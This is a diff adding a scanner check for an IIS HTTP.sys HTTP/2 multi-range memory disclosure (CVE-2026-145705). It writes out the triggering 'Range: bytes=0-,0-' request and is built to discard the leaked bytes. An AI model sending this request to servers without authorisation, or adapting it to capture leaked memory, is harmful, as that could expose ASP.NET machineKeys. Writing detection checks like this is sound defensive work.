@@ -1,0 +1,156 @@
+# Microsoft Windows HTTP.sys / IIS "IIS2Bleed" — multi-range memory disclosure over
+# HTTP/2, CVE-2026-145705 (Elastic Security Labs / Microsoft advisory).
+#
+# HTTP.sys reads past a cached file when it serves a syntactically valid multi-range
+# request (two open-ended byte ranges) over HTTP/2 and returns adjacent memory.
+# Benign proof: a static file is fetched (this primes the HTTP.sys cache and gives its
+# length), then asked again with `Range: bytes=0-,0-` over HTTP/2. A fixed server answers
+# a multipart reply of about twice the file length; a vulnerable one answers a far larger
+# 206. Leaked bytes are never stored or printed: the evidence holds lengths and whether a
+# machineKey marker was seen. One extra request, for a path that does not exist, must not
+# answer 206, so a server that answers every Range with a big 206 is not reported.
+#
+# CVSS: NVD / vendor 7.5.
+uid: d5d01a25-1133-4472-ab39-f21da1c95f84
+name: "Microsoft IIS HTTP.sys multi-range memory disclosure over HTTP/2 (IIS2Bleed, CVE-2026-145705)"
+description: |
+  Checks whether a Microsoft IIS / HTTP.sys server discloses adjacent memory when a
+  cached static file is requested with two open-ended byte ranges over HTTP/2. The
+  test first fetches /iisstart.htm (or /welcome.png) over HTTP/2, which primes the
+  HTTP.sys cache and gives the file length, then repeats the request with the header
+  "Range: bytes=0-,0-". A patched server answers a multipart/byteranges 206 of about
+  twice the file length; a vulnerable one answers a 206 that is much larger. The same
+  Range request for a path that does not exist must not answer 206, so a server that
+  returns a big 206 to any Range is not reported. Only Microsoft-HTTPAPI / Microsoft-IIS
+  servers are tested. The leaked bytes are never kept: the finding reports only the
+  reply length and whether a machineKey marker appeared. The test sends three requests.
+cves: [CVE-2026-145705]
+cvss: 7.5
+severity: high
+category: file-read
+confidence_base: 0.30
+tags: [iis, microsoft, http-sys, http2, iis2bleed, memory-disclosure, machinekey, unauthenticated]
+services: [https]
+author: noctis
+version: "1.0.0"
+references:
+  - "https://nvd.nist.gov/vuln/detail/CVE-2026-145705"
+  - "https://www.elastic.co/security-labs/threat-command/nemesiis-iis2bleed-detection"
+  - "https://bleepingcomputer.com/news/security/windows-iis2bleed-flaw-lets-hackers-steal-aspnet-keys-gain-rce"
+
+steps:
+  - id: marker
+    action: script
+    code: |
+      "noctis" + oob_token.sub_string(0, 8)
+    store_as: tok
+
+  - id: init-prime
+    action: set_var
+    var_name: prime
+    var_value: {status: 0, headers: {}, body: ""}
+
+  - id: init-prime-b
+    action: set_var
+    var_name: prime_b
+    var_value: {status: 0, headers: {}, body: ""}
+
+  - id: init-leak
+    action: set_var
+    var_name: leak
+    var_value: {status: 0, headers: {}, body: ""}
+
+  - id: init-ctl
+    action: set_var
+    var_name: ctl
+    var_value: {status: 0, headers: {}, body: ""}
+
+  # Priming request: a plain HTTP/2 GET of a stock static file.
+  - id: prime
+    action: http_request
+    http_version: "2"
+    tls_insecure: true
+    follow_redirects: false
+    port: "{{port}}"
+    method: GET
+    path: /iisstart.htm
+    timeout_secs: 10
+    store_as: prime
+
+  - id: prime-b
+    action: http_request
+    condition: "prime.status != 200"
+    http_version: "2"
+    tls_insecure: true
+    follow_redirects: false
+    port: "{{port}}"
+    method: GET
+    path: /welcome.png
+    timeout_secs: 10
+    store_as: prime_b
+
+  - id: pick
+    action: script
+    code: |
+      let p = if prime.status == 200 { prime } else { prime_b };
+      let path = if prime.status == 200 { "/iisstart.htm" } else { "/welcome.png" };
+      let srv = if "server" in p.headers { p.headers["server"] } else { "" };
+      let iis = ereg(`(?i)microsoft-(httpapi|iis)`, srv);
+      let len = if "content-length" in p.headers { p.headers["content-length"].parse_int() } else { p.body.len() };
+      if p.status == 200 && iis && len > 0 { #{ path: path, len: len } } else { #{ path: "", len: 0 } }
+    store_as: target
+
+  - id: range
+    action: http_request
+    condition: 'target.path != ""'
+    http_version: "2"
+    tls_insecure: true
+    follow_redirects: false
+    port: "{{port}}"
+    method: GET
+    path: "{{target.path}}"
+    headers:
+      Range: "bytes=0-,0-"
+    timeout_secs: 10
+    store_as: leak
+
+  # Control: the same Range request for a path that does not exist.
+  - id: range-absent
+    action: http_request
+    condition: 'target.path != "" && leak.status == 206'
+    http_version: "2"
+    tls_insecure: true
+    follow_redirects: false
+    port: "{{port}}"
+    method: GET
+    path: "/{{tok}}.htm"
+    headers:
+      Range: "bytes=0-,0-"
+    timeout_secs: 10
+    store_as: ctl
+
+  - id: verdict
+    action: script
+    condition: 'target.path != "" && leak.status == 206 && ctl.status != 0 && ctl.status != 206'
+    code: |
+      let n = if "content-length" in leak.headers { leak.headers["content-length"].parse_int() } else { leak.body.len() };
+      let key = stridx(leak.body, "machineKey") >= 0;
+      if n > 2 * target.len + 1024 {
+        "leak: HTTP/2 multi-range 206 of " + n + " bytes for a " + target.len + " byte file; machineKey marker seen: " + key
+      } else { "" }
+    store_as: ev
+
+  - id: report
+    action: match
+    condition: 'type_of(ev) == "string" && ev != ""'
+    source: ev
+    pattern: '^leak:'
+    on_match:
+      finding:
+        title: "Microsoft IIS HTTP.sys multi-range memory disclosure over HTTP/2 (IIS2Bleed, CVE-2026-145705)"
+        description: "A stock static file asked over HTTP/2 with the header \"Range: bytes=0-,0-\" was answered with a 206 reply much larger than twice the file, while the same Range request for a missing path was not answered 206. HTTP.sys reads past the cached file and returns adjacent memory, which can include web.config and its machineKey, to an unauthenticated client (CVE-2026-145705)."
+        remediation: "Install the December 2026 Windows cumulative update that fixes HTTP.sys (separate from the .NET Framework update). Rotate the ASP.NET machineKey values of every site served by the host, since they may already have been read."
+        confidence_delta: 0.45
+        qod: 75
+        evidence: "{{ev}}"
+      stop: true
